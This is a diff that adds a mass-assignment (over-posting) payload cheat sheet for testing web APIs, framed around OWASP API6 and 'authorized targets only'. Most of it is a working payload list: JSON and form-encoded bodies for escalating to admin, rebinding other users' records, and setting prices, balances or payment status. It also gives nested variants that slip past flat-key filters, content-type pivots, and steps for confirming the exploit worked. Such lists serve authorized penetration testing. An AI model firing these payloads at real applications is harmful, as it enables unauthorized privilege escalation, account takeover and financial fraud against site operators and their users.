@@ -1,0 +1,60 @@
+# Mass Assignment / Autobinding / Over-posting
+# Send extra object fields the UI never exposes; the framework binds them straight
+# to the model → privilege escalation, price tampering, ownership change.
+# (OWASP API6:2019 Mass Assignment.) Authorized targets only.
+
+# ── How to find the hidden fields ──────────────────────────────────────────────
+# 1) Read the GET response for the object — every field it returns is a candidate
+#    to WRITE back in the PUT/POST (role, status, balance, verified, owner_id...).
+# 2) Diff the admin vs user representation; check JS/mobile bundles and GraphQL
+#    schema for extra attributes.
+# 3) Register/create, then capture the object and add fields on update.
+
+# ── Privilege / role escalation ───────────────────────────────────────────────
+{"username":"me","role":"admin"}
+{"email":"me@x.com","isAdmin":true}
+{"admin":true}
+{"is_admin":1}
+{"isStaff":true}
+{"permissions":["admin"]}
+{"roles":["ROLE_ADMIN"]}
+{"group":"administrators"}
+{"account_type":"premium"}
+{"verified":true,"email_verified":true}
+{"accessLevel":9999}
+
+# ── Account / ownership takeover ───────────────────────────────────────────────
+{"id":1002}                       # rebind to another user's record
+{"user_id":1002}
+{"owner":"victim"}
+{"organization_id":2}
+{"tenant":"otherco"}
+
+# ── Financial / business-logic ─────────────────────────────────────────────────
+{"price":0}
+{"amount":0.01}
+{"discount":100}
+{"balance":1000000}
+{"credits":99999}
+{"status":"paid"}
+{"approved":true}
+
+# ── Nested / wrapper variants (bypass a flat-key filter) ──────────────────────
+{"user":{"role":"admin"}}
+{"data":{"attributes":{"isAdmin":true}}}            # JSON:API shape
+{"profile":{"permissions":["admin"]}}
+user[role]=admin                                     # form-encoded
+user.role=admin
+attributes[admin]=true
+
+# ── Content-type / format pivot ────────────────────────────────────────────────
+# If JSON is filtered, try XML, form-urlencoded, or multipart — different binder.
+# GraphQL input objects often accept fields the REST DTO rejects.
+
+# ── Create vs update ────────────────────────────────────────────────────────────
+# A field blocked on PATCH may be settable at CREATE (POST) time, and vice-versa.
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# Re-fetch the object (ideally from an admin or second-account view) and show the
+# protected field actually changed (you're now admin / price is 0 / you own 1002's
+# record). Reflecting the field in the response isn't proof it persisted.
